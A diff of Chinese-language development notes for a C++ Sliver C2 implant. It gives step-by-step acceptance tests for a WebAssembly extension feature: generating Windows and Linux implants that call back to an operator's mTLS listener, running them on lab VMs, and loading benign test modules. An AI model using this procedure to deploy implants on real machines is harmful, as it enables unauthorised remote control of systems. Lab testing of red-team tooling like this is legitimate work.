@@ -3118,16 +3118,93 @@ Windows `session+https`（implant `4aa9891`，session RAINY_RHINOCEROS）`socks5
 - **自测**：WSL gate-ON ctest **18 项 / 17 通过**（旧 `config_self_check` 失败不计），新增 `ext_runner` 与 `wasm_rpc`（真实 handler 级：gzip 注册 → list → exec hello → 缺失报错 → deregister → 二次 deregister 报错）；MinGW / MSVC gate-ON 构建通过，gate-OFF 构建仍通过（WSL 16 项、MinGW、MSVC）。
 - 记录：`97 #102`；补丁：`implant-cpp/build/patch/wasm_ext_runtime.py`、`wasm_ext_rpc.py`、`wasm_callargs.py` 等。
 
-### 56.3 验收步骤（Windows，https 或 mtls 均可）
+### 56.3 验收步骤（Windows 目标，详细版）
 
-1. 重新 `generate-cpp`（用新源码，`--debug-file` 可留）→ VM 运行新植入体 → `use <session>`；建议先清掉 VM 上旧 implant 进程，确认会话名是新植入体。
-2. `wasm ls` → 期望 `No wasm extensions registered`（或此前已注册的列表）。
-3. `wasm D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/wasi-hello.wasm`
-   期望：`Registering wasm extension ...` → `Executed wasm extension 'wasi-hello.wasm' successfully` → 输出 `hello`；再 `wasm ls` 应列出 `wasi-hello.wasm`。
-4. MemFS：在该机器上建一个文本文件（例如 `C:\Users\Dokey\Desktop\cat-test.txt`，内容 `memfs-ok`），执行
-   `wasm -f C:\Users\Dokey\Desktop\cat-test.txt D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/wasi-cat.wasm`
-   期望输出包含该文件内容（`preopened` 是模块打印的 preopen 名，属于常见输出的一部分）。
-5. 扩展命令链路：建目录 `ext-hello/`，放入 `hello.wasm`（拷贝 `wasi-hello.wasm`）和 `extension.json`：
+> 下面所有「本机」= 操作者 Windows 机器（跑 console / sliver-server 的那台，`D:\GOPATH\src\C2\sliver`）。
+> **wasm 夹具、data.txt、ext-hello 目录都在操作者本机创建**；目标 VM 上只需要放并运行生成的 implant exe，别的什么都不用拷。
+
+**0. 前置检查（一次性）**
+
+1. server 已经是重编后的新二进制（见 `§56.5`）：重启过、用的是 `sliver-server-wasm.exe`（或替换过的经 `562d8a6b` 重编的 `sliver-server.exe`）。
+2. listener 已存在：`listeners` 能看到 mtls `192.168.109.1:8888`（或 https `192.168.109.1:8443`）。
+3. 本机夹具存在（仓库自带，无需新建）：
+   - `D:\GOPATH\src\C2\sliver\implant-cpp\tests\fixtures\wasi-hello.wasm`（stdout 打印 `hello\n`，exit 0）
+   - `D:\GOPATH\src\C2\sliver\implant-cpp\tests\fixtures\wasi-cat.wasm`（先写 preopen 名，再按固定名 **`data.txt`** 打开并打印其内容）
+
+**1. 生成 Windows implant（本机 console）**
+
+```text
+generate-cpp --mtls 192.168.109.1 --os windows --arch amd64 --format exe --toolchain mingw --save D:/GOPATH/src/C2/sliver/output/
+```
+
+- 期望 `artifact` 约 **746 KiB（763904 B 左右）**，并给出 `Implant saved to …\output\<名字>.exe`。
+- 若还是约 597 KiB（611328 B），说明 server 仍是旧构建 → 回到 `§56.5`。
+
+**2. 在目标 VM 上运行（VM 侧只需这一步）**
+
+- 把上一步 `output\<名字>.exe` 拷进 Windows VM（192.168.109.154，桌面即可）。
+- VM 上先清掉旧植入体进程（任务管理器结束之前那批 implant exe，或 `taskkill /IM <旧名字>.exe /F`），再双击/命令行运行新 exe。
+- 本机 console：`sessions` 看到新会话 → `use <会话ID>`；确认会话名 = 刚生成的 `<名字>`（不是上一轮遗留的旧植入体）。
+
+**3. `wasm ls`（应空）**
+
+```text
+wasm ls
+```
+
+期望：`No wasm extensions registered`。
+
+**4. `wasm` 注册 + 执行 hello（本机文件）**
+
+```text
+wasm D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/wasi-hello.wasm
+```
+
+期望输出：
+
+```text
+[*] Added 0 files from 0 directories to memfs (0 B)
+[*] Registering wasm extension 'D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/wasi-hello.wasm' ...
+[*] Executed wasm extension 'wasi-hello.wasm' successfully
+hello
+```
+
+（`hello` 为模块 stdout 原样输出；注册名 = `filepath.Base` = `wasi-hello.wasm`。）
+随后：
+
+```text
+wasm ls
+```
+
+期望列出 `wasi-hello.wasm`。
+
+**5. MemFS（本机新建 `data.txt`）**
+
+- 在本机新建文本文件 **`C:\Users\Dokey\Desktop\data.txt`**，内容一行 `memfs-ok`（带换行，共 9 字节）。
+  **文件名必须是 `data.txt`**：`wasi-cat.wasm` 固定 `path_open("data.txt")`，而 MemFS 的键就是 `--file` 本地路径的 basename。
+- 执行：
+
+```text
+wasm -f C:\Users\Dokey\Desktop\data.txt D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/wasi-cat.wasm
+```
+
+期望输出（关键看 `memfs-ok`）：
+
+```text
+[*] Adding 'C:\Users\Dokey\Desktop\data.txt' to memfs (9 bytes)
+[*] Added 1 file(s) to memfs
+…
+[*] Executed wasm extension 'wasi-cat.wasm' successfully
+memfs-ok
+```
+
+- `wasm ls` 现在应列出 `wasi-hello.wasm` 和 `wasi-cat.wasm`。
+
+**6. `extensions install` → 扩展命令链路（本机新建 `ext-hello` 目录）**
+
+1. 在本机建目录 `D:\GOPATH\src\C2\sliver\output\ext-hello\`
+2. 把 `implant-cpp\tests\fixtures\wasi-hello.wasm` 拷为该目录下的 `hello.wasm`
+3. 在该目录新建 `extension.json`，内容：
 
 ```json
 {
@@ -3150,11 +3227,72 @@ Windows `session+https`（implant `4aa9891`，session RAINY_RHINOCEROS）`socks5
 }
 ```
 
-   - `extensions install D:/path/ext-hello`（确认 y）→ 提示安装/新增命令 `hello`；
-   - 运行 `hello` → 期望 `Successfully executed hello` + `Got output: hello`（call-extension 走 `RegisterExtension` + `CallExtension`，WASI argv 含 `wasi`）；
-   - `extensions load D:/path/ext-hello`（确认覆盖后）再跑 `hello` → 同样成功（临时加载）；
-   - `extensions rm hello-ext`（确认 y）→ 命令消失。
-6. 观察 `ping` / `whoami` 正常、会话不掉线；用 `--debug` 版本时日志里应有 `rpc: register-wasm ...`、`rpc: exec-wasm ... exit 0`。
+4. console 执行（提示确认时输入 `y`）：
+
+```text
+extensions install D:/GOPATH/src/C2/sliver/output/ext-hello
+```
+
+期望：安装成功提示，并新增命令 `hello`（`help` 里可见）。
+5. 运行：
+
+```text
+hello
+```
+
+期望：
+
+```text
+[*] Executing hello ...
+[*] Successfully executed hello
+[*] Got output:
+hello
+```
+
+（链路：`ListExtensions(92)` 判缓存 → `RegisterExtension(90)` 发 wasm（sha256 名）→ `CallExtension(91)` 执行，Args→argv。）
+
+**7. `extensions load`（临时加载）**
+
+- 先 `extensions rm hello-ext` 并确认，或者干脆重开 console（`load` 会提示命令已存在，确认覆盖 `y` 即可）。然后：
+
+```text
+extensions load D:/GOPATH/src/C2/sliver/output/ext-hello
+```
+
+期望：`Added hello command: test wasm extension`；再执行 `hello` 同样得到 `Got output: hello`。
+
+**8. `extensions rm`（移除）**
+
+```text
+extensions rm hello-ext
+```
+
+确认 `y`，期望 `Extensions from hello-ext removed`；之后输入 `hello` 应提示命令不存在（补全里也消失）。
+
+**9. 收尾**
+
+```text
+ping
+whoami
+wasm ls
+```
+
+期望：`Pong`、`whoami` 正常、`wasm ls` 仍列出已注册模块（内存缓存，直到植入体重连/退出）；会话不掉线。
+
+### 56.3.1 Linux 目标（Kali 192.168.109.142）：同样的测试方式，仅 3 处不同
+
+1. **生成**：仍在操作者本机 console 执行，把 `--os windows --toolchain mingw` 换成 `--os linux --arch amd64`（toolchain 用 zig，自动/或 `--toolchain zig`）：
+
+   ```text
+   generate-cpp --mtls 192.168.109.1 --os linux --arch amd64 --format exe --save D:/GOPATH/src/C2/sliver/output/
+   ```
+
+   产物在 `output/` 下，是 ELF 可执行文件（无 `.exe` 后缀）。
+2. **运行**：把产物拷到 Kali（192.168.109.142），先清掉旧的 Linux implant 进程，`chmod +x <产物>` 后运行；本机 console `sessions` → `use <新会话>`（会话名应是新植入体名）。
+3. **其余验收命令完全一样**：`wasm ls`、`wasm D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/wasi-hello.wasm`、`wasm -f …data.txt …wasi-cat.wasm`、`extensions install/load/rm` + `hello`。
+   - 夹具 wasm、`data.txt`、`ext-hello/` 仍然在**操作者本机**（客户端读本地文件再发给植入体；WASI 模块本身跨平台）；Kali 上不需要创建任何测试文件。
+   - `extension.json` 已带 `os: "linux", arch: "amd64"` 的 files 条目，客户端会按目标平台自动挑 `hello.wasm`（同一个 wasm 文件两个平台通用）。
+   - Linux 上的期望输出与 Windows 相同。
 
 ### 56.4 判据与已知限制
 
